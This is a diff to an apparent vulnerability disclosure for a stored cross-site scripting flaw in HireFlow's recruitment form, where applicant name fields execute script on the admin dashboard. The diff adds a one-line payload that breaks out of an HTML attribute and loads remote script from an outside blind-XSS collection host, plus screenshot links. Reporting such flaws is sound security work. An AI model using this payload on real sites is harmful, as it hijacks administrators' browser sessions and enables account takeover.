@@ -16,31 +16,36 @@ HireFlow's recruitment form accepts user-controlled content in First Name, Last 
 
 **Administrative URL:** https://hireflow.pwnedbox.site/admin/index.php
 
-## POC (Proof of Concept)
-
 **Payload Used:**
 
-<!-- Insert your independently verified test payload here. -->
+```html
+'"><script src=https://xss.report/c/yash0801></script>
+```
 
-**Screenshot 1: Test Input in Applicant Information Fields**
+## POC (Proof of Concept)
 
+**Screenshot 1: Payload Input in Applicant Information Fields**
 
-**Screenshot 2: Completed Application Form Before Submission**
-
-
-**Screenshot 3: Successful Application Receipt**
-
-
-**Screenshot 4: Administrative Authentication Page**
+<img width="959" height="502" alt="image" src="https://github.com/user-attachments/assets/85e966f1-f49c-4465-81ad-9856210f1798" />
+<img width="959" height="504" alt="image" src="https://github.com/user-attachments/assets/26c4a427-02fd-4d31-b0c7-a81e1c4064ec" />
 
 
-**Screenshot 5: Stored Application in the Recruitment Dashboard**
+**Screenshot 2: Successful Application Receipt**
+
+<img width="959" height="501" alt="image" src="https://github.com/user-attachments/assets/02801097-7e28-4a1e-825a-0471253ff897" />
+
+**Screenshot 3: Administrative Authentication Page**
+
+<img width="959" height="503" alt="image" src="https://github.com/user-attachments/assets/68e62023-4bcb-4ba6-bd8c-61ac4bc5cac4" />
+
+**Screenshot 4: Stored Application in the Recruitment Dashboard**
+
+<img width="959" height="500" alt="image" src="https://github.com/user-attachments/assets/4170c64e-7cce-4def-94fa-fe8528f5ad07" />
+
+**Screenshot 5: Proof of Execution Associated with the Administrative Page**
 
 
-**Screenshot 6: Proof of Execution Associated with the Administrative Page**
-
-
-**Screenshot 7: Non-sensitive Browser Evidence Confirming Execution**
+**Screenshot 6: Non-sensitive Browser Evidence Confirming Execution**
 
 
 ## Impact
